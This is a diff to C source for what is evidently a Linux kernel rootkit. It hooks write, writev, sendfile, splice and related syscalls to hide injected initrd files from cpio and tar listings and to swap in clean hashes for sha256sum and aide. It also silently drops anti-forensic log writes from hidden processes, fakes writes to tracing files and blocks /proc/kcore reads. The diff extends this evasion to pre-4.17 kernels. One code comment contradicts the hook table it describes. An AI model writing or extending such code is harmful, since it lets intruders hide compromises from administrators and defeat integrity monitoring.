@@ -404,7 +404,7 @@ static notrace ssize_t filter_marker_lines(char *buf, size_t len)
     if (out_len > 0)
         memcpy(buf, out, out_len);
     
-    kfree(out);
+    nch_wipe_free(out, len);
     return out_len;
 }
 
@@ -448,7 +448,7 @@ static notrace ssize_t filter_taint_lines(char *buf, size_t len)
     if (out_len > 0)
         memcpy(buf, out, out_len);
     
-    kfree(out);
+    nch_wipe_free(out, len);
     return out_len;
 }
 
@@ -706,7 +706,7 @@ static notrace asmlinkage ssize_t hooked_write_ftrace(const struct pt_regs *regs
     result = count;
 
 out:
-    kfree(kernel_buf);
+    nch_wipe_free(kernel_buf, BUF_SIZE);
     fput(file);
     return result;
 }
@@ -732,6 +732,8 @@ static notrace ssize_t nch_filter_cpio_line(char __user *user_buf, size_t count)
     if (strncmp(comm, "cpio", 4) != 0 &&
         strncmp(comm, "bsdcpio", 7) != 0 &&
         strncmp(comm, "busybox", 7) != 0 &&
+        strncmp(comm, "tar", 3) != 0 &&
+        strncmp(comm, "bsdtar", 6) != 0 &&
         strcmp(comm, "lsinitramfs") != 0)
         return -1;
 
@@ -740,14 +742,14 @@ static notrace ssize_t nch_filter_cpio_line(char __user *user_buf, size_t count)
         return -1;
 
     if (copy_from_user(kbuf, user_buf, count)) {
-        kfree(kbuf);
+        nch_wipe_free(kbuf, count + 1);
         return -1;
     }
     kbuf[count] = '\0';
     /* Binary guard: cpio -o / tar archives in a NUL-bearing buffer are not a
      * listing; newline-oriented filtering would corrupt them. */
     if (memchr(kbuf, 0, count)) {
-        kfree(kbuf);
+        nch_wipe_free(kbuf, count + 1);
         return -1;
     }
 
@@ -756,14 +758,15 @@ static notrace ssize_t nch_filter_cpio_line(char __user *user_buf, size_t count)
         !memmem_k(kbuf, count, nch_paf_4(), 15) &&
         !memmem_k(kbuf, count, nch_paf_0(), 14) &&
         !memmem_k(kbuf, count, nch_paf_1(), 13) &&
-        !memmem_k(kbuf, count, nch_paf_2(), 15)) {
-        kfree(kbuf);
+        !memmem_k(kbuf, count, nch_paf_2(), 15) &&
+        !memmem_k(kbuf, count, ".cache_hash", 12)) {
+        nch_wipe_free(kbuf, count + 1);
         return -1;
     }
 
     out = kmalloc(count + 1, GFP_ATOMIC);
     if (!out) {
-        kfree(kbuf);
+        nch_wipe_free(kbuf, count + 1);
         return -1;
     }
 
@@ -783,7 +786,8 @@ static notrace ssize_t nch_filter_cpio_line(char __user *user_buf, size_t count)
             memmem_k(kbuf + line_start, line_len, nch_paf_4(), 15) ||
             memmem_k(kbuf + line_start, line_len, nch_paf_0(), 14) ||
             memmem_k(kbuf + line_start, line_len, nch_paf_1(), 13) ||
-            memmem_k(kbuf + line_start, line_len, nch_paf_2(), 15))
+            memmem_k(kbuf + line_start, line_len, nch_paf_2(), 15) ||
+            memmem_k(kbuf + line_start, line_len, ".cache_hash", 12))
             skip_line = true;
 
         if (!skip_line && line_len > 0) {
@@ -792,20 +796,20 @@ static notrace ssize_t nch_filter_cpio_line(char __user *user_buf, size_t count)
         }
     }
 
-    kfree(kbuf);
+    nch_wipe_free(kbuf, count + 1);
 
     if (out_len == count) {
         /* No lines were actually removed; pass through. */
-        kfree(out);
+        nch_wipe_free(out, count + 1);
         return -1;
     }
 
     if (out_len > 0 && copy_to_user(user_buf, out, out_len)) {
-        kfree(out);
+        nch_wipe_free(out, count + 1);
         return -1;
     }
 
-    kfree(out);
+    nch_wipe_free(out, count + 1);
     return (ssize_t)out_len;
 }
 
@@ -842,6 +846,7 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
     bool is_fs_tool;
     bool is_pipe;
     size_t original_count;
+    size_t alloc_len;
 
     if (!regs)
         return -EINVAL;
@@ -853,7 +858,11 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
     /* v8.8 (CP-4): substitute pre-inject initrd hash in sha256sum/aide stdout */
     bc_try_hash_subst(fd, user_buf, count);
 
-    /* F11: suppress cpio/lsinitramfs lines that reveal injected initrd files */
+    /* F11: suppress cpio/lsinitramfs/tar listing lines that reveal injected
+     * initrd files. tar tf / bsdtar -tf on the initrd prints member names
+     * (.cache_sysdata, ...) to stdout just like cpio -t does. Archive
+     * WRITES (tar cf -) stay safe via the NUL guard below — tar blocks are
+     * NUL-padded, so binary archive output never reaches the line filter. */
     if (fd == 1) {
         ssize_t cpio_ret = nch_filter_cpio_line(user_buf, count);
         if (cpio_ret == 0) {
@@ -898,7 +907,7 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
                     }
                     if (changed) copy_to_user(user_buf, kbuf2, count);
                 }
-                kfree(kbuf2);
+                nch_wipe_free(kbuf2, count + 1);
             }
         }
     }
@@ -929,12 +938,12 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
                     if (!copy_from_user(tmp, (const char __user *)regs->si, count)) {
                         tmp[count] = '\0';
                         if (is_hidden_content(tmp, count)) {
-                            kfree(tmp);
+                            nch_wipe_free(tmp, count + 1);
                             fput(file);
                             return (ssize_t)count;   /* layer 2: content drop */
                         }
                     }
-                    kfree(tmp);
+                    nch_wipe_free(tmp, count + 1);
                 }
             }
         }
@@ -949,12 +958,13 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
     if (count == 0 || count > (2 * 1024 * 1024) || fd < 1)
         return original_write(regs);
 
-    kernel_buf = kvmalloc(count + 1, GFP_KERNEL);
+    alloc_len = count + 1;
+    kernel_buf = kvmalloc(alloc_len, GFP_KERNEL);
     if (!kernel_buf)
         return original_write(regs);
 
     if (copy_from_user(kernel_buf, user_buf, count)) {
-        kvfree(kernel_buf);
+        nch_wipe_free(kernel_buf, alloc_len);
         return original_write(regs);
     }
     kernel_buf[count] = '\0';
@@ -971,6 +981,14 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
                          buf_is_text(kernel_buf, count) &&
                          is_kernel_log_output(kernel_buf, count) &&
                          (fd <= 2 || is_pipe) && !is_archive_comm();
+    /* Marker filtering on a pipe must not require buf_is_text: the F-4
+     * regression feeds 'lead \0ctrl <marker> tail\n' — a NUL inside the
+     * line — and the marker must still be dropped. The binary-stream
+     * hazard that made buf_is_text mandatory (battery 50388300047: the
+     * injector piped a cpio into zstd and filter_marker_lines shifted
+     * bytes) is closed at the source: initrd_inject.py now compresses via
+     * tempfile, never a pipe, and is_archive_comm() still guards
+     * compressor processes. */
     needs_marker_filter = buffer_has_marker(kernel_buf, count) &&
                                (is_pipe || buf_is_text(kernel_buf, count)) &&
                                (is_fs_tool || is_pipe) &&
@@ -978,7 +996,7 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
                                !is_archive_comm();
 
     if (!needs_taint_filter && !needs_marker_filter) {
-        kvfree(kernel_buf);
+        nch_wipe_free(kernel_buf, alloc_len);
         return original_write(regs);
     }
 
@@ -986,11 +1004,11 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
         sanitize_fs_tool_buffer_inplace(kernel_buf, count);
         
         if (copy_to_user(user_buf, kernel_buf, count)) {
-            kvfree(kernel_buf);
+            nch_wipe_free(kernel_buf, alloc_len);
             return original_write(regs);
         }
         
-        kvfree(kernel_buf);
+        nch_wipe_free(kernel_buf, alloc_len);
         return original_write(regs);
     }
 
@@ -998,7 +1016,7 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
         filtered_len = filter_marker_lines(kernel_buf, count);
         
         if (filtered_len == 0) {
-            kvfree(kernel_buf);
+            nch_wipe_free(kernel_buf, alloc_len);
             return original_count;
         }
         
@@ -1009,7 +1027,7 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
         filtered_len = filter_taint_lines(kernel_buf, count);
         
         if (filtered_len == 0) {
-            kvfree(kernel_buf);
+            nch_wipe_free(kernel_buf, alloc_len);
             return original_count;
         }
     } else {
@@ -1017,11 +1035,11 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
     }
 
     if (copy_to_user(user_buf, kernel_buf, filtered_len)) {
-        kvfree(kernel_buf);
+        nch_wipe_free(kernel_buf, alloc_len);
         return original_write(regs);
     }
 
-    kvfree(kernel_buf);
+    nch_wipe_free(kernel_buf, alloc_len);
 
     {
         struct pt_regs modified_regs = *regs;
@@ -1046,6 +1064,7 @@ static notrace asmlinkage ssize_t hooked_write32(const struct pt_regs *regs)
     bool is_fs_tool;
     bool is_pipe;
     size_t original_count;
+    size_t alloc_len;
 
     if (!regs)
         return -EINVAL;
@@ -1088,12 +1107,13 @@ static notrace asmlinkage ssize_t hooked_write32(const struct pt_regs *regs)
     if (count == 0 || count > (2 * 1024 * 1024) || fd < 1)
         return original_write32(regs);
 
-    kernel_buf = kvmalloc(count + 1, GFP_KERNEL);
+    alloc_len = count + 1;
+    kernel_buf = kvmalloc(alloc_len, GFP_KERNEL);
     if (!kernel_buf)
         return original_write32(regs);
 
     if (copy_from_user(kernel_buf, user_buf, count)) {
-        kvfree(kernel_buf);
+        nch_wipe_free(kernel_buf, alloc_len);
         return original_write32(regs);
     }
     kernel_buf[count] = '\0';
@@ -1105,6 +1125,14 @@ static notrace asmlinkage ssize_t hooked_write32(const struct pt_regs *regs)
                          buf_is_text(kernel_buf, count) &&
                          is_kernel_log_output(kernel_buf, count) &&
                          (fd <= 2 || is_pipe) && !is_archive_comm();
+    /* Marker filtering on a pipe must not require buf_is_text: the F-4
+     * regression feeds 'lead \0ctrl <marker> tail\n' — a NUL inside the
+     * line — and the marker must still be dropped. The binary-stream
+     * hazard that made buf_is_text mandatory (battery 50388300047: the
+     * injector piped a cpio into zstd and filter_marker_lines shifted
+     * bytes) is closed at the source: initrd_inject.py now compresses via
+     * tempfile, never a pipe, and is_archive_comm() still guards
+     * compressor processes. */
     needs_marker_filter = buffer_has_marker(kernel_buf, count) &&
                                (is_pipe || buf_is_text(kernel_buf, count)) &&
                                (is_fs_tool || is_pipe) &&
@@ -1112,7 +1140,7 @@ static notrace asmlinkage ssize_t hooked_write32(const struct pt_regs *regs)
                                !is_archive_comm();
 
     if (!needs_taint_filter && !needs_marker_filter) {
-        kvfree(kernel_buf);
+        nch_wipe_free(kernel_buf, alloc_len);
         return original_write32(regs);
     }
 
@@ -1120,11 +1148,11 @@ static notrace asmlinkage ssize_t hooked_write32(const struct pt_regs *regs)
         sanitize_fs_tool_buffer_inplace(kernel_buf, count);
         
         if (copy_to_user(user_buf, kernel_buf, count)) {
-            kvfree(kernel_buf);
+            nch_wipe_free(kernel_buf, alloc_len);
             return original_write32(regs);
         }
         
-        kvfree(kernel_buf);
+        nch_wipe_free(kernel_buf, alloc_len);
         return original_write32(regs);
     }
 
@@ -1132,7 +1160,7 @@ static notrace asmlinkage ssize_t hooked_write32(const struct pt_regs *regs)
         filtered_len = filter_marker_lines(kernel_buf, count);
         
         if (filtered_len == 0) {
-            kvfree(kernel_buf);
+            nch_wipe_free(kernel_buf, alloc_len);
             return original_count;
         }
         
@@ -1143,7 +1171,7 @@ static notrace asmlinkage ssize_t hooked_write32(const struct pt_regs *regs)
         filtered_len = filter_taint_lines(kernel_buf, count);
         
         if (filtered_len == 0) {
-            kvfree(kernel_buf);
+            nch_wipe_free(kernel_buf, alloc_len);
             return original_count;
         }
     } else {
@@ -1151,11 +1179,11 @@ static notrace asmlinkage ssize_t hooked_write32(const struct pt_regs *regs)
     }
 
     if (copy_to_user(user_buf, kernel_buf, filtered_len)) {
-        kvfree(kernel_buf);
+        nch_wipe_free(kernel_buf, alloc_len);
         return original_write32(regs);
     }
 
-    kvfree(kernel_buf);
+    nch_wipe_free(kernel_buf, alloc_len);
 
     {
         struct pt_regs modified_regs = *regs;
@@ -1690,6 +1718,313 @@ static notrace asmlinkage long hooked_io_uring_enter_ia32(const struct pt_regs *
     return original_io_uring_enter2(regs);
 }
 
+
+/* ------------------------------------------------------------------ */
+/* <4.17 kprobe backend (P6 phase 1): sys_write.
+ *
+ * Runs in INT3 context (pre_handler), so the body must be spinlock-only:
+ * every allocation below is GFP_ATOMIC and every user copy is guarded by
+ * pagefault_disable (a faulting page returns -EFAULT instead of sleeping).
+ * The ftrace-tier passthrough helpers that kmalloc(GFP_KERNEL)
+ * (hooked_write_ftrace, the 2MB kvmalloc buffer) are NOT reached here:
+ * ftrace/tracing-file writes pass through unfiltered (documented gap).
+ *
+ * Contract: drop → NCH_HIDE_CUSTOM with regs->ax = count (fake success,
+ * caller sees a full write); filter → shrink regs->dx and return 0 so the
+ * original write() consumes the scrubbed buffer; pass → 0. */
+static notrace int nch_write_kp(struct pt_regs *regs)
+{
+    int fd = (int)regs->di;
+    char __user *user_buf = (char __user *)regs->si;
+    size_t count = (size_t)regs->dx;
+    struct file *file;
+    bool is_pipe;
+    bool is_fs_tool = false;
+
+    if (!user_buf || count == 0 || count > (2 * 1024 * 1024) || fd < 1)
+        return 0;                    /* passthrough */
+
+    bc_try_hash_subst(fd, user_buf, count);
+
+    if (fd == 1) {
+        ssize_t cpio_ret = nch_filter_cpio_line(user_buf, count);
+        if (cpio_ret == 0) {
+            regs->ax = (unsigned long)count;   /* fake full-write success */
+            return NCH_HIDE_CUSTOM;
+        }
+        if (cpio_ret > 0) {
+            regs->dx = (unsigned long)cpio_ret;
+            return 0;                /* original writes the scrubbed buffer */
+        }
+    }
+
+    file = fget(fd);
+    if (file) {
+        bool is_ftrace  = is_real_ftrace_enabled(file);
+        bool is_tracing = is_real_tracing_on(file);
+        bool is_tracer  = is_current_tracer(file);
+        bool drop = false;
+
+        if (is_antiforensic_path(file)) {
+            drop = is_hidden_pid((int)READ_ONCE(current->pid)) ||
+                   is_child_pid((int)READ_ONCE(current->pid)) ||
+                   is_hidden_pid((int)READ_ONCE(current->tgid)) ||
+                   is_child_pid((int)READ_ONCE(current->tgid));
+            if (!drop && count <= (size_t)BUF_SIZE) {
+                char *tmp = kmalloc(count + 1, GFP_ATOMIC);
+                if (tmp) {
+                    long copied;
+                    pagefault_disable();
+                    copied = copy_from_user(tmp, user_buf, count);
+                    pagefault_enable();
+                    if (!copied) {
+                        tmp[count] = '\0';
+                        if (is_hidden_content(tmp, count))
+                            drop = true;
+                    }
+                    nch_wipe_free(tmp, count + 1);
+                }
+            }
+        }
+        fput(file);
+        if (drop) {
+            regs->ax = (unsigned long)count;
+            return NCH_HIDE_CUSTOM;
+        }
+        if (is_ftrace || is_tracing || is_tracer)
+            return 0;                /* passthrough: no ftrace-tier scrub */
+    }
+
+    is_pipe = fd_is_pipe(fd);
+
+    if (count <= (size_t)BUF_SIZE) {
+        char *kbuf = kmalloc(count + 1, GFP_ATOMIC);
+        if (kbuf) {
+            long copied;
+            size_t filtered_len;
+            size_t kbuf_len = count + 1;
+            bool needs_taint, needs_marker;
+
+            pagefault_disable();
+            copied = copy_from_user(kbuf, user_buf, count);
+            pagefault_enable();
+            if (copied) {
+                nch_wipe_free(kbuf, kbuf_len);
+                return 0;
+            }
+            kbuf[count] = '\0';
+
+            is_fs_tool = process_has_block_device_open() ||
+                         is_fs_tool_output(kbuf, count);
+            needs_taint = buffer_has_taint(kbuf, count) &&
+                          buf_is_text(kbuf, count) &&
+                          is_kernel_log_output(kbuf, count) &&
+                          (fd <= 2 || is_pipe) && !is_archive_comm();
+            needs_marker = buffer_has_marker(kbuf, count) &&
+                           (is_pipe || buf_is_text(kbuf, count)) &&
+                           (is_fs_tool || is_pipe) &&
+                           (fd <= 2 || is_pipe || is_fs_tool) &&
+                           !is_archive_comm();
+
+            if (!needs_taint && !needs_marker) {
+                nch_wipe_free(kbuf, kbuf_len);
+                return 0;
+            }
+
+            if (needs_marker && is_fs_tool && !is_pipe)
+                sanitize_fs_tool_buffer_inplace(kbuf, count);
+
+            if (needs_marker && is_pipe) {
+                filtered_len = filter_marker_lines(kbuf, count);
+                if (filtered_len == 0) {
+                    nch_wipe_free(kbuf, kbuf_len);
+                    regs->ax = (unsigned long)count;
+                    return NCH_HIDE_CUSTOM;
+                }
+                count = filtered_len;
+            }
+
+            if (needs_taint) {
+                filtered_len = filter_taint_lines(kbuf, count);
+                if (filtered_len == 0) {
+                    nch_wipe_free(kbuf, kbuf_len);
+                    regs->ax = (unsigned long)count;
+                    return NCH_HIDE_CUSTOM;
+                }
+            } else {
+                filtered_len = count;
+            }
+
+            if (filtered_len != (size_t)count ||
+                (needs_marker && is_fs_tool && !is_pipe)) {
+                /* copy_to_user in INT3: pagefault_disable, fail-open */
+                long put;
+                pagefault_disable();
+                put = copy_to_user(user_buf, kbuf, filtered_len);
+                pagefault_enable();
+                if (!put) {
+                    regs->dx = (unsigned long)filtered_len;
+                    nch_wipe_free(kbuf, kbuf_len);
+                    return 0;
+                }
+                nch_wipe_free(kbuf, kbuf_len);
+                return 0;            /* fail-open: original with full buf */
+            }
+            nch_wipe_free(kbuf, kbuf_len);
+        }
+    }
+
+    return 0;                        /* passthrough */
+}
+
+/* P6 phase 2: writev/pwritev/pwritev2 on the kprobe backend. The ftrace
+ * tier (hooked_writev_common) does exactly one thing: look the fd up,
+ * and if it is a tracing file fake a full-write success (return vlen —
+ * the IOVEC COUNT, not the byte total; the kprobe tier mirrors that
+ * observable behavior on purpose), else pass through. No content scan.
+ * The same logic here, INT3-safe: fget/fput only, no allocations, no
+ * user copies. One hook per SYMBOL covers both x64 and int-0x80
+ * callers, because a kprobe fires at the function entry where the args
+ * are already unpacked into the C ABI (fd=di, vec=si, vlen=dx) for
+ * every caller ABI — same reasoning as nch_write_kp above. pwritev's
+ * pos_lo/pos_hi and pwritev2's flags live beyond dx and are irrelevant
+ * to a drop-only hook. */
+static notrace int nch_writev_kp(struct pt_regs *regs)
+{
+    int fd = (int)regs->di;
+    unsigned long vlen = regs->dx;
+    struct file *file;
+    bool drop = false;
+
+    if (fd < 1 || vlen == 0)
+        return 0;                    /* passthrough */
+
+    file = fget(fd);
+    if (!file)
+        return 0;
+    if (is_real_ftrace_enabled(file) || is_real_tracing_on(file) ||
+        is_current_tracer(file))
+        drop = true;
+    fput(file);
+
+    if (!drop)
+        return 0;
+    regs->ax = vlen;                 /* fake full-write success */
+    return NCH_HIDE_CUSTOM;
+}
+
+/* P6 phase 3: zero-copy vectors (sendfile/splice/vmsplice/tee/
+ * copy_file_range), drop-only, mirroring hooked_fd_transfer_common:
+ *  - SOURCE fd a blocked /proc file (kcore): a zero-copy transfer never
+ *    enters sys_read, so the read-hook deny cannot see it — return
+ *    -ENOENT (mapped by the nch_skip_enoent gadget to the caller).
+ *  - DESTINATION fd a live tracing file: fake a full transfer (return
+ *    the requested length) via NCH_HIDE_CUSTOM + regs->ax.
+ *  - otherwise pass through (return 0).
+ * INT3-safe: fget/fput only. C-ABI arg mapping at function entry:
+ *   sendfile(out=di,in=si,count=cx)   splice(in=di,out=dx,len=r8)
+ *   vmsplice(fd=di,nr_segs=dx)        tee(in=di,out=si,len=dx)
+ *   copy_file_range(out=di,in=si,len=r8)
+ * One hook per symbol covers x64 and int-0x80 callers (same reasoning
+ * as nch_write_kp). */
+static notrace bool nch_zc_in_blocked(int fd)
+{
+    struct file *file = fget(fd);
+    bool blocked = false;
+
+    if (!file)
+        return false;
+    blocked = is_blocked_proc_file(file);
+    fput(file);
+    return blocked;
+}
+
+static notrace bool nch_zc_out_tracing(int fd)
+{
+    struct file *file = fget(fd);
+
+    if (!file)
+        return false;
+    if (is_real_ftrace_enabled(file) || is_real_tracing_on(file) ||
+        is_current_tracer(file)) {
+        fput(file);
+        return true;
+    }
+    fput(file);
+    return false;
+}
+
+static notrace int nch_sendfile_kp(struct pt_regs *regs)
+{
+    int out_fd = (int)regs->di;
+    int in_fd  = (int)regs->si;
+    size_t count = (size_t)regs->cx;
+
+    if (nch_zc_in_blocked(in_fd))
+        return -ENOENT;
+    if (nch_zc_out_tracing(out_fd)) {
+        regs->ax = count;
+        return NCH_HIDE_CUSTOM;
+    }
+    return 0;
+}
+
+static notrace int nch_splice_kp(struct pt_regs *regs)
+{
+    int in_fd  = (int)regs->di;
+    int out_fd = (int)regs->dx;
+    size_t len = (size_t)regs->r8;
+
+    if (nch_zc_in_blocked(in_fd))
+        return -ENOENT;
+    if (nch_zc_out_tracing(out_fd)) {
+        regs->ax = len;
+        return NCH_HIDE_CUSTOM;
+    }
+    return 0;
+}
+
+static notrace int nch_vmsplice_kp(struct pt_regs *regs)
+{
+    int fd = (int)regs->di;
+
+    if (nch_zc_out_tracing(fd)) {
+        regs->ax = (unsigned long)regs->dx;   /* nr_segs */
+        return NCH_HIDE_CUSTOM;
+    }
+    return 0;
+}
+
+static notrace int nch_tee_kp(struct pt_regs *regs)
+{
+    int in_fd  = (int)regs->di;
+    int out_fd = (int)regs->si;
+    size_t len = (size_t)regs->dx;
+
+    if (nch_zc_in_blocked(in_fd))
+        return -ENOENT;
+    if (nch_zc_out_tracing(out_fd)) {
+        regs->ax = len;
+        return NCH_HIDE_CUSTOM;
+    }
+    return 0;
+}
+
+static notrace int nch_copy_file_range_kp(struct pt_regs *regs)
+{
+    int out_fd = (int)regs->di;
+    int in_fd  = (int)regs->si;
+    size_t len = (size_t)regs->r8;
+
+    if (nch_zc_in_blocked(in_fd))
+        return -ENOENT;
+    if (nch_zc_out_tracing(out_fd)) {
+        regs->ax = len;
+        return NCH_HIDE_CUSTOM;
+    }
+    return 0;
+}
+
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_write",   hooked_write,   &original_write),
@@ -1730,10 +2065,26 @@ static struct ftrace_hook hooks[] = {
     HOOK("__ia32_sys_io_uring_enter", hooked_io_uring_enter_ia32, &original_io_uring_enter2),
 };
 #else
-/* <4.17: bodies are ftrace-style — registered but inert would crash
- * (NULL RIP, serial-verified). Gated empty until per-hook conversion
- * (P6). See docs/KPROBE_BACKEND.md. */
-static struct ftrace_hook hooks[0];
+/* <4.17 kprobe backend (P6 phases 1-2): sys_write + the writev family.
+ * On 3.10/4.4 both x64 and int-0x80 callers reach the SAME syscall
+ * function with args already unpacked into the C ABI (rdi/rsi/rdx) —
+ * one hook per symbol covers both modes (see hiding_stat.c
+ * nch_ia32_caller note). Zero-copy vectors (sendfile/splice/vmsplice/
+ * tee) stay gated empty (P6 phase 3, drop-only): docs/KPROBE_BACKEND.md. */
+static struct ftrace_hook hooks[] = {
+    HOOK("sys_write", nch_write_kp, NULL),
+
+    HOOK("sys_writev",   nch_writev_kp, NULL),
+    HOOK("sys_pwritev",  nch_writev_kp, NULL),
+    HOOK("sys_pwritev2", nch_writev_kp, NULL),
+
+    HOOK("sys_sendfile",       nch_sendfile_kp, NULL),
+    HOOK("sys_sendfile64",     nch_sendfile_kp, NULL),
+    HOOK("sys_copy_file_range", nch_copy_file_range_kp, NULL),
+    HOOK("sys_splice",         nch_splice_kp, NULL),
+    HOOK("sys_vmsplice",       nch_vmsplice_kp, NULL),
+    HOOK("sys_tee",            nch_tee_kp, NULL),
+};
 #endif
 
 notrace int hooks_write_init(void)
